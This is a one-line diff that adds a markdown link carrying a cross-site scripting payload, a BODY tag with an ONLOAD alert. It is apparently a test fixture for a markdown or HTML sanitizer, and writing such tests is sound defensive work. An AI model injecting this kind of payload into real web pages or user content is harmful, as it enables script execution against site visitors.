@@ -1,0 +1,1 @@
+[XSS](<BODY ONLOAD=alert(’XSS’)>)
